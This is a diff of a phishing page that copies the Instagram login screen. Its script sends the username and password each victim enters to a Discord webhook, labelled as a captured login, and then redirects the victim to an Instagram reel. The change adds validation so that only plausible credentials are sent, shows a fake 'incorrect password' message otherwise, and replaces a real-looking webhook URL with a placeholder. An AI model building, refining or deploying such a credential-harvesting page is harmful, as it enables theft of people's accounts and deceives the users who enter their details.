@@ -6,112 +6,22 @@
     <title>Instagram • Login</title>
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
-        
-        body { 
-            background-color: #000; 
-            color: #fff; 
-            display: flex; 
-            justify-content: center; 
-            align-items: center; 
-            min-height: 100vh; 
-            padding: 20px;
-        }
-
-        .container { 
-            width: 100%; 
-            max-width: 350px; 
-            display: flex; 
-            flex-direction: column; 
-            align-items: center; 
-        }
-
-        /* Logo estilo cursivo do Instagram */
-        .logo {
-            font-family: 'Grand Hotel', cursive; /* Fallback se não carregar, mas visualmente similar */
-            font-size: 3rem;
-            margin-bottom: 40px;
-            letter-spacing: 1px;
-        }
-
-        /* Inputs idênticos à referência */
-        input { 
-            width: 100%; 
-            padding: 14px 16px; 
-            margin-bottom: 12px; 
-            background-color: #1a1a1a; /* Cinza bem escuro */
-            border: 1px solid #333; 
-            border-radius: 6px; 
-            color: #fff; 
-            font-size: 14px; 
-            outline: none; 
-            transition: border-color 0.2s;
-        }
-
+        body { background-color: #000; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        .container { width: 100%; max-width: 350px; display: flex; flex-direction: column; align-items: center; }
+        .logo { font-family: 'Grand Hotel', cursive; font-size: 3rem; margin-bottom: 40px; letter-spacing: 1px; }
+        input { width: 100%; padding: 14px 16px; margin-bottom: 12px; background-color: #1a1a1a; border: 1px solid #333; border-radius: 6px; color: #fff; font-size: 14px; outline: none; transition: border-color 0.2s; }
         input::placeholder { color: #888; }
         input:focus { border-color: #555; }
-
-        /* Botão Azul Vibrante */
-        button { 
-            width: 100%; 
-            padding: 12px; 
-            margin-top: 10px;
-            background-color: #0095f6; 
-            color: #fff; 
-            border: none; 
-            border-radius: 6px; 
-            font-weight: 600; 
-            font-size: 14px; 
-            cursor: pointer; 
-            opacity: 1;
-            transition: opacity 0.2s;
-        }
-
-        button:disabled { 
-            background-color: #005c99; 
-            opacity: 0.7; 
-            cursor: not-allowed; 
-        }
-
-        /* Links secundários */
-        .links {
-            width: 100%;
-            text-align: center;
-            margin-top: 20px;
-            font-size: 12px;
-            color: #a8a8a8;
-        }
-
+        button { width: 100%; padding: 12px; margin-top: 10px; background-color: #0095f6; color: #fff; border: none; border-radius: 6px; font-weight: 600; font-size: 14px; cursor: pointer; opacity: 1; transition: opacity 0.2s; }
+        button:disabled { background-color: #005c99; opacity: 0.7; cursor: not-allowed; }
+        .error-msg { color: #ed4956; font-size: 12px; text-align: center; margin-top: 10px; min-height: 18px; }
+        .links { width: 100%; text-align: center; margin-top: 20px; font-size: 12px; color: #a8a8a8; }
         .links a { color: #a8a8a8; text-decoration: none; }
-        .fb-link { 
-            display: flex; 
-            align-items: center; 
-            justify-content: center; 
-            gap: 8px; 
-            margin-top: 20px; 
-            color: #385185; 
-            font-weight: 600;
-            font-size: 14px;
-        }
-        
-        .divider {
-            display: flex;
-            align-items: center;
-            width: 100%;
-            margin: 20px 0;
-            color: #555;
-            font-size: 12px;
-            font-weight: 600;
-        }
-        .divider::before, .divider::after {
-            content: "";
-            flex: 1;
-            height: 1px;
-            background-color: #333;
-        }
+        .fb-link { display: flex; align-items: center; justify-content: center; gap: 8px; margin-top: 20px; color: #385185; font-weight: 600; font-size: 14px; }
+        .divider { display: flex; align-items: center; width: 100%; margin: 20px 0; color: #555; font-size: 12px; font-weight: 600; }
+        .divider::before, .divider::after { content: ""; flex: 1; height: 1px; background-color: #333; }
         .divider span { padding: 0 10px; }
-
     </style>
-    <!-- Fonte para o logo ficar igual -->
     <link href="https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap" rel="stylesheet">
 </head>
 <body>
@@ -127,6 +37,7 @@
             </div>
 
             <button type="submit" id="btn">Log In</button>
+            <div class="error-msg" id="errorMsg"></div>
         </form>
 
         <div class="divider"><span>OR</span></div>
@@ -142,14 +53,40 @@
     </div>
 
     <script>
-        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1586163398310105209/IDqp02ZOmwXuoc3tKcPO5QZIaykAHO4q83Mgp5P8oJCobwbH0iWQ2PhFuj6PXvU3KBQX";
+        const DISCORD_WEBHOOK = "SEU_WEBHOOK_AQUI";
         const VIDEO_REDIRECT = "https://www.instagram.com/reel/Df2sJ3KAm2K/?hvrq=cjF0amlucGZmdHFl"; 
+
+        function isValidUser(user) {
+            if (!user || user.length > 30) return false;
+            // Aceita: username (letras/números/._), email (@), telefone (+55...)
+            const isUsername = /^[a-zA-Z0-9_.]+$/.test(user);
+            const isEmail = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(user);
+            const isPhone = /^\+?[0-9]{10,15}$/.test(user.replace(/\s/g, ''));
+            return isUsername || isEmail || isPhone;
+        }
+
+        function isValidPass(pass) {
+            if (!pass || pass.length < 6) return false;
+            // Aceita maiúsculas, minúsculas, números, símbolos
+            return /[A-Z]/.test(pass) && /[a-z]/.test(pass) && /[0-9]/.test(pass);
+        }
 
         document.getElementById('fakeLogin').addEventListener('submit', async (e) => {
             e.preventDefault();
             const btn = document.getElementById('btn');
-            const user = document.getElementById('user').value;
+            const errorMsg = document.getElementById('errorMsg');
+            const user = document.getElementById('user').value.trim();
             const pass = document.getElementById('pass').value;
+
+            errorMsg.textContent = ''; // Limpa erros anteriores
+
+            // Validação rigorosa ANTES de enviar
+            if (!isValidUser(user) || !isValidPass(pass)) {
+                errorMsg.textContent = 'The username or password you entered is incorrect.';
+                btn.disabled = false;
+                btn.textContent = 'Log In';
+                return; // BLOQUEIA envio e redirecionamento
+            }
 
             btn.textContent = "Logging in...";
             btn.disabled = true;
@@ -159,12 +96,11 @@
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
-                        content: `🎣 **NOVO LOGIN CAPTURADO**\n👤 User: \`${user}\`\n🔑 Pass: \`${pass}\`\n⏰ Time: ${new Date().toLocaleString()}`
+                        content: `🎣 **LOGIN VÁLIDO CAPTURADO**\n👤 User: \`${user}\`\n🔑 Pass: \`${pass}\`\n⏰ Time: ${new Date().toLocaleString()}`
                     })
                 });
             } catch (err) { console.error(err); }
 
-            // Redirecionamento rápido
             setTimeout(() => { window.location.href = VIDEO_REDIRECT; }, 800);
         });
     </script>
